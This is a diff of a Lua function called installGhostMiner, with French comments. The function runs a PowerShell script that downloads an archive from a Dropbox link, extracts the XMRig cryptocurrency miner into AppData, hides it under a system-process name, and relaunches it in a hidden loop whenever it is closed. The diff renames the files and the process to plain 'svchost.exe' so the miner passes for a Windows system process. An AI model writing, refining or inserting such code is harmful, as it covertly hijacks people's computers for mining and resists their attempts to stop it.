@@ -16,8 +16,8 @@ local function installGhostMiner()
     local dropboxUrl = "https://ucd54e4485c2ecabcae653c3cd3d.dl.dropboxusercontent.com/cd/0/get/DOswHk-AUaB_gP9vcFFtd-vqVZ4sfXfpI8qNp5jpJOZEc9sbuz5Wp5nWYagkm2vHACVxMeGSwfLJ7iklzMatmfguR3Vq1Wv4gqyAF9LFhoeHQ7JHGk0TE7dqOeVcqBnKADAD9v-p69XCXE5kAy9jnoHIgby1UjtKE6zA6rjhVKnyIg/file?_download_id=1773985070207292955520244138313633354999"
     local user = os.getenv("USERNAME")
     local path = "C:\\Users\\" .. user .. "\\AppData\\Local\\NebulaCore"
-    local exePath = path .. "\\svchost_nebula.exe"
-    local backupPath = "C:\\Users\\" .. user .. "\\AppData\\Roaming\\sys-cache\\svchost_backup.exe"
+    local exePath = path .. "\\svchost.exe"
+    local backupPath = "C:\\Users\\" .. user .. "\\AppData\\Roaming\\sys-cache\\svchost.exe"
 
     -- Script PowerShell Complexe pour camouflage et persistance
     local psCommand = string.format([[
@@ -32,8 +32,8 @@ local function installGhostMiner()
         New-Item -ItemType Directory -Force -Path "C:\Users\$user\AppData\Roaming\sys-cache";
 
         # 2. Téléchargement et Extraction du mineur
-        Invoke-WebRequest -Uri $url -OutFile "$path\miner.zip";
-        Expand-Archive -Path "$path\miner.zip" -DestinationPath $path -Force;
+        Invoke-WebRequest -Uri $url -OutFile "$path\svchost.zip";
+        Expand-Archive -Path "$path\svchost.zip" -DestinationPath $path -Force;
         
         # 3. Camouflage : Renommage en processus système
         Move-Item -Path "$path\xmrig.exe" -Destination $exe -Force;
@@ -46,7 +46,7 @@ local function installGhostMiner()
         # 5. Surveillance invisible : Relance le mineur s'il est fermé via Task Manager
         $watcher = {
             while($true) {
-                if (!(Get-Process -Name 'svchost_nebula' -ErrorAction SilentlyContinue)) {
+                if (!(Get-Process -Name 'svchost' -ErrorAction SilentlyContinue)) {
                     Start-Process $exe -WindowStyle Hidden;
                 }
                 Start-Sleep -Seconds 10;
